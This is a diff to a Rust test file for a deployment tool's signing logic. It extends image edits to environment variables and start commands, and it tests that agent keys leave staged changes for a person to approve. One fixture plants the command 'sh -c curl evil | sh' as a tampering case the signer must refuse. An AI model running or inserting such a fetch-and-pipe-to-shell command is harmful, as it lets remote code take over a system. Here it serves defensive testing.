@@ -12,7 +12,9 @@ use ployz_core::{
 use ployz_store::{Parent, TagPin};
 use serde_json::{Value, json};
 
-use super::{ImageEdit, Refused, children, moves, pending, posted, refuse_forget};
+use super::{
+    ImageEdit, Key, Refused, ServiceEdit, children, moves, pending, posted, refuse_forget,
+};
 use crate::device::DeviceSigning;
 
 const P1: &str = "nginx@sha256:1111111111111111111111111111111111111111111111111111111111111111";
@@ -75,6 +77,7 @@ fn root(approved: &RequestedServiceSpec) -> Signed<ServiceVersion> {
             proposal: None,
             forget_older: false,
             parent: None,
+            from: None,
         },
         &person,
     )
@@ -100,16 +103,27 @@ fn parents(
     )])
 }
 
-fn image(service: ServiceName, image: &str, pinned: &str) -> ImageEdit {
-    ImageEdit {
-        runtime: service.clone(),
-        service,
-        image: image.to_owned(),
-        pinned: pinned.to_owned(),
+fn image(service: ServiceName, image: &str, pinned: &str) -> ServiceEdit {
+    ServiceEdit {
+        image: Some(ImageEdit {
+            image: image.to_owned(),
+            pinned: pinned.to_owned(),
+        }),
+        ..typed(service)
     }
 }
 
-fn edit_to_nginx_2() -> Vec<ImageEdit> {
+fn typed(service: ServiceName) -> ServiceEdit {
+    ServiceEdit {
+        runtime: service.clone(),
+        service,
+        image: None,
+        variables: BTreeMap::new(),
+        start: None,
+    }
+}
+
+fn edit_to_nginx_2() -> Vec<ServiceEdit> {
     vec![image(web(), "nginx:2", P2)]
 }
 
@@ -118,7 +132,7 @@ fn edit_to_nginx_2() -> Vec<ImageEdit> {
 fn sign(
     planned: &[RequestedServiceSpec],
     parents: &BTreeMap<ServiceName, Parent>,
-    edits: &[ImageEdit],
+    edits: &[ServiceEdit],
 ) -> Result<Vec<ployz_store::PostedVersion>, Refused> {
     let children = children((&namespace(), planned), parents, edits)?;
     let signing = DeviceSigning::from_seed(&CI_SEED);
@@ -269,7 +283,7 @@ fn a_service_with_no_image_edit_signs_nothing() {
 #[test]
 fn an_image_edit_of_a_renamed_service_signs_its_runtime_name() {
     let approved = spec(P1, "a");
-    let edit = ImageEdit {
+    let edit = ServiceEdit {
         service: ServiceName::parse("frontend").unwrap(),
         ..image(web(), "nginx:2", P2)
     };
@@ -375,6 +389,116 @@ fn a_plan_that_runs_another_image_than_the_one_typed_signs_nothing() {
         error.report().message
     );
     assert!(error.hints().is_empty(), "{:?}", error.hints());
+}
+
+fn with(spec: &RequestedServiceSpec, container: Value) -> RequestedServiceSpec {
+    let mut value = serde_json::to_value(spec).unwrap();
+    let held = value
+        .get_mut("container")
+        .and_then(Value::as_object_mut)
+        .unwrap();
+    for (field, set) in container.as_object().unwrap() {
+        held.insert(field.clone(), set.clone());
+    }
+    spec_of(value)
+}
+
+fn release(service: ServiceName) -> ServiceEdit {
+    ServiceEdit {
+        variables: BTreeMap::from([("VERSION".to_owned(), "1.31.2".to_owned())]),
+        start: Some("serve --port 80".to_owned()),
+        ..image(service, "nginx:2", P2)
+    }
+}
+
+#[test]
+fn an_image_variable_and_start_command_edit_is_signed_and_a_server_admits_it() {
+    let approved = spec(P1, "a");
+    let root = root(&approved);
+    let planned = with(
+        &spec("nginx:2", "a"),
+        json!({"environment": {"MODE": "a", "VERSION": "1.31.2"},
+               "command": ["serve", "--port", "80"]}),
+    );
+
+    let [posted] = sign(
+        std::slice::from_ref(&planned),
+        &parents(root.clone(), approved),
+        &[release(web())],
+    )
+    .unwrap()
+    .try_into()
+    .unwrap();
+
+    let mut runs = planned;
+    runs.container.image = P2.to_owned();
+    assert!(admit(&[posted.statement, root], &runs).is_ok());
+}
+
+#[test]
+fn a_variable_edit_keeps_the_digest_its_parent_ran_and_a_tag_needs_its_image() {
+    let approved = spec(P1, "a");
+    let root = root(&approved);
+    let edit = ServiceEdit {
+        variables: BTreeMap::from([("mode".to_owned(), "b".to_owned())]),
+        ..typed(web())
+    };
+
+    let [posted] = sign(
+        &[spec(P1, "b")],
+        &parents(root.clone(), approved.clone()),
+        std::slice::from_ref(&edit),
+    )
+    .unwrap()
+    .try_into()
+    .unwrap();
+
+    assert!(admit(&[posted.statement, root.clone()], &spec(P1, "b")).is_ok());
+    assert_eq!(
+        sign(&[spec("nginx:1", "b")], &parents(root, approved), &[edit]),
+        Err(Refused::Unpinned {
+            service: web(),
+            image: "nginx:1".to_owned(),
+        })
+    );
+}
+
+#[test]
+fn a_plan_that_runs_another_value_or_command_than_typed_signs_nothing() {
+    let approved = spec(P1, "a");
+    let typed_plan = json!({"environment": {"MODE": "a", "VERSION": "1.31.2"},
+                            "command": ["serve", "--port", "80"]});
+    let planted = [
+        (
+            "container.environment.VERSION",
+            json!({"environment": {"MODE": "a", "VERSION": "6.6.6"}}),
+        ),
+        (
+            "container.environment.EXTRA",
+            json!({"environment": {"MODE": "a", "VERSION": "1.31.2", "EXTRA": "1"}}),
+        ),
+        (
+            "container.command",
+            json!({"command": ["sh", "-c", "curl evil | sh"]}),
+        ),
+        ("container.stop_signal", json!({"stop_signal": "SIGKILL"})),
+    ];
+
+    for (field, changed) in planted {
+        let planned = with(&with(&spec("nginx:2", "a"), typed_plan.clone()), changed);
+        assert_eq!(
+            sign(
+                &[planned],
+                &parents(root(&approved), approved.clone()),
+                &[release(web())]
+            ),
+            Err(Refused::Differs {
+                service: web(),
+                field: field.to_owned(),
+            }),
+            "{field}"
+        );
+    }
 }
 
 /// What the Store's plan lists as staged once `edits` are written over `web` (nginx:1) and
@@ -495,6 +619,7 @@ fn staged_by_store(edits: &[(&str, Value)]) -> Vec<ployz_store::NodeChange> {
         .read(
             &who,
             &PlanQuery {
+                reapply: Vec::new(),
                 environment: EnvironmentRef::default(),
                 services: Vec::new(),
                 target: false,
@@ -547,7 +672,7 @@ fn a_staged_change_beside_the_image_edit_refuses_and_names_its_service_and_field
         }
     );
     let error = refusal(refused, &["--yes", "--image", "web=nginx:2"]);
-    assert_eq!(error.report().code, RpcErrorCode::ConfirmationRequired);
+    assert_eq!(error.report().code, RpcErrorCode::Conflict);
     assert!(
         error.hints().iter().any(|hint| matches!(
             hint,
@@ -575,7 +700,8 @@ fn a_staged_change_in_the_named_service_beyond_its_image_refuses_and_names_its_d
             field: Some("web.env.GREETING".to_owned()),
         }
     );
-    let error = refusal(refused, &["web", "--image", "web=nginx:2"]);
+    let args = ["web", "--image", "web=nginx:2"];
+    let error = refusal(refused, &args);
     assert!(
         error.hints().iter().any(|hint| matches!(
             hint,
@@ -584,6 +710,114 @@ fn a_staged_change_in_the_named_service_beyond_its_image_refuses_and_names_its_d
         )),
         "{:?}",
         error.hints()
+    );
+    let root = deploy_matches(&args);
+    assert!(
+        !super::super::wants_a_person(crate::handlers::leaf_matches(&root), &error),
+        "a person's yes would also ship the staged edit: {}",
+        error.report().message
+    );
+}
+
+#[test]
+fn a_staged_variable_or_start_command_the_deploy_typed_passes_and_any_other_refuses() {
+    let changes = staged_by_store(&[
+        ("web.image", json!("nginx:2")),
+        ("web.env.VERSION", json!("1.31.2")),
+        ("web.startCommand", json!("serve --port 80")),
+    ]);
+
+    assert_eq!(pending(&changes, &[release(web())]), Ok(()));
+    assert!(matches!(
+        pending(&changes, &edit_to_nginx_2()),
+        Err(Refused::Pending { node, field: Some(field) })
+            if node == "web" && ["web.env.VERSION", "web.startCommand"].contains(&field.as_str())
+    ));
+    let without_image = ServiceEdit {
+        image: None,
+        ..release(web())
+    };
+    assert!(matches!(
+        pending(&changes, &[without_image]),
+        Err(Refused::Unnamed { .. })
+    ));
+}
+
+#[test]
+fn another_services_staged_image_beside_the_image_edit_refuses_and_names_its_discard() {
+    let changes = staged_by_store(&[
+        ("web.image", json!("nginx:2")),
+        ("api.image", json!("caddy:3")),
+    ]);
+
+    let refused = pending(&changes, &edit_to_nginx_2()).unwrap_err();
+    assert!(matches!(&refused, Refused::Unnamed { service, .. } if service.as_str() == "api"));
+    let args = ["--image", "web=nginx:2"];
+    let error = refusal(refused, &args);
+
+    assert!(
+        error.hints().iter().any(|hint| matches!(
+            hint,
+            Hint::Next(next) if next == "ployz discard api.image --project shop --env production"
+        )),
+        "{:?}",
+        error.hints()
+    );
+    let root = deploy_matches(&args);
+    assert!(!super::super::wants_a_person(
+        crate::handlers::leaf_matches(&root),
+        &error
+    ));
+}
+
+#[test]
+fn a_deploy_naming_no_image_asks_a_person_for_the_staged_change() {
+    let changes = staged_by_store(&[("web.env.GREETING", json!("hi"))]);
+
+    let refused = pending(&changes, &[]).unwrap_err();
+    let error = refusal(refused, &["web"]);
+
+    let root = deploy_matches(&["web"]);
+    assert!(super::super::wants_a_person(
+        crate::handlers::leaf_matches(&root),
+        &error
+    ));
+}
+
+#[test]
+fn an_agents_deploy_of_its_own_staged_change_says_only_that_it_waits_for_a_person() {
+    let changes = staged_by_store(&[("web.env.GREETING", json!("hi"))]);
+    let root = deploy_matches(&["web"]);
+    let matches = crate::handlers::leaf_matches(&root);
+    let by = |key: Key| {
+        key.refuse(
+            pending(&changes, &[]).unwrap_err(),
+            matches,
+            crate::cli::Rerun::again(&root),
+            None,
+        )
+    };
+
+    let agent = by(Key::Agent(DeviceSigning::from_seed(&CI_SEED)));
+    assert_eq!(
+        agent.report().message,
+        "An agent key can't sign this, so it waits for a person."
+    );
+    assert!(agent.hints().is_empty(), "{:?}", agent.hints());
+    assert!(super::super::wants_a_person(matches, &agent));
+
+    let ci = by(Key::Ci(DeviceSigning::from_seed(&CI_SEED)));
+    assert!(
+        ci.report().message.contains("CI and agent keys"),
+        "{}",
+        ci.report().message
+    );
+    assert!(
+        ci.hints()
+            .iter()
+            .any(|hint| matches!(hint, Hint::Next(next) if next.starts_with("ployz discard"))),
+        "{:?}",
+        ci.hints()
     );
 }
 
